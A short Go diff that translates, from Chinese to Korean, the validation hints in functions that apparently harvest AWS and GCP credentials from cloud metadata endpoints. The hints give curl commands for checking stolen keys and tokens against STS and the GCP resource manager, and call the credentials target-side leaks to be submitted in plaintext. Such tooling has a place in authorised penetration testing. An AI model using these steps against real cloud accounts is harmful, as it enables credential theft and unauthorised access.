@@ -76,10 +76,10 @@ func fetchAWSCreds(ctx context.Context, client *http.Client, metaURL string) []C
 		}
 		if cred := parseAWSCredJSON(cbody); cred != nil {
 			cred.Role = role
-			cred.ValidationHint = "用提取的凭据调 STS GetCallerIdentity 确认有效性：" +
+			cred.ValidationHint = "추출한 자격 증명으로 STS GetCallerIdentity를 호출해 유효성을 확인하세요:" +
 				"curl --aws-sigv4 \"aws:amz/" + regionHint() + ":sts\" --user \"AKIA...:SECRET\" " +
 				"-H \"x-amz-security-token: <SessionToken>\" https://sts.amazonaws.com/?Action=GetCallerIdentity&Version=2011-06-15 " +
-				"（Kali curl ≥7.75 支持 --aws-sigv4；凭据为目标侧泄露物，递交时明文保真）"
+				"(Kali curl ≥7.75는 --aws-sigv4를 지원합니다; 자격 증명은 대상 측 유출물이므로 제출 시 평문을 그대로 보존하세요)"
 			out := append([]CloudCredentials{}, *cred)
 			return out
 		}
@@ -112,8 +112,8 @@ func fetchGCPToken(ctx context.Context, client *http.Client, metaURL string) []C
 	return []CloudCredentials{{
 		Provider: "gcp",
 		Fields:   map[string]string{"access_token": tok.AccessToken, "token_type": tok.TokenType, "expiry": tok.Expiry},
-		ValidationHint: "用提取的 access_token 调 GCP API 确认有效性（只读）：curl -H \"Authorization: Bearer <token>\" " +
-			"https://cloudresourcemanager.googleapis.com/v1/projects ——返回的项目列表即凭据有效证据（明文保真递交）。",
+		ValidationHint: "추출한 access_token으로 GCP API를 호출해 유효성 확인(읽기 전용): curl -H \"Authorization: Bearer <token>\" " +
+			"https://cloudresourcemanager.googleapis.com/v1/projects —— 반환된 프로젝트 목록이 곧 자격 증명 유효성의 증거입니다(평문 그대로 전달).",
 	}}
 }
 
